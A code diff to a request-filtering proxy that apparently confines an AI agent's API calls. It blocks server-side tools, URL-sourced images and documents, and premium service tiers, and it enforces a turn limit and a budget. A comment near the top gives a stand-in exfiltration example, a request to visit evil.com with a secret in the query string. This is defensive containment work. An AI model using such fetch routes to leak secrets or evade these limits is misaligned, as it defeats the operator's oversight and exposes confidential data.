@@ -11,7 +11,10 @@ Turned away at the door:
 - requests for tools that run on Anthropic's side, such as fetching a web page. Those
   would be a back door: "please visit evil.com/?secret=..." leaks without using our
   network at all;
-- requests for a model that is too expensive for this job, or for premium speed;
+- requests for a model that is too expensive for this job, or for premium speed or
+  priority service;
+- pictures or documents given as a web address. Anthropic would fetch them, so the
+  address itself could carry secrets out;
 - request number N+1. This is the turn limit, kept where Claude cannot argue with it;
 - requests without money. The doorman reads Anthropic's own token counts from each
   answer, pays from the job's purse and shuts the door when it is empty. If one answer
@@ -131,6 +134,13 @@ def _checked(
         raise _RefusedError("that model has no price in the settings")
     if request.get("speed", "standard") != "standard" or request.get("inference_geo"):
         raise _RefusedError("surcharges are not allowed")
+    if request.get("service_tier", "standard_only") not in ("standard_only", "auto"):
+        raise _RefusedError("surcharges are not allowed")
+    if "service_tier" in request:
+        # "auto" may use priority capacity, which can cost more. Standard it is.
+        request["service_tier"] = "standard_only"
+    if _carried_out(request.get("messages")) or _carried_out(request.get("system")):
+        raise _RefusedError("things to fetch from the web are not allowed")
     tools = request.get("tools") or []
     if not isinstance(tools, list) or any(
         not isinstance(tool, dict) or tool.get("type", "custom") != "custom"
@@ -141,6 +151,30 @@ def _checked(
         return json.dumps(request, allow_nan=False, separators=(",", ":")).encode()
     except (ValueError, RecursionError):
         raise _RefusedError("the body is not JSON") from None
+
+
+_SOURCES: Final[frozenset[str]] = frozenset({"base64", "text", "content"})
+"""Ways a picture or document may arrive: inside the request. Not "url", which makes
+Anthropic fetch it, and not "file", which points at uploads this door never allowed."""
+
+
+def _carried_out(value: Any) -> bool:
+    """Return whether anything, however deeply nested, asks Anthropic to fetch a thing.
+
+    Tool results can hold pictures and documents too, so the whole request is searched,
+    not only the top of each message. JSON was already limited in depth by the parser.
+    """
+    waiting = [value]
+    while waiting:
+        item = waiting.pop()
+        if isinstance(item, dict):
+            source = item.get("source")
+            if isinstance(source, dict) and source.get("type") not in _SOURCES:
+                return True
+            waiting.extend(item.values())
+        elif isinstance(item, list):
+            waiting.extend(item)
+    return False
 
 
 def _known_betas(header: str) -> str:
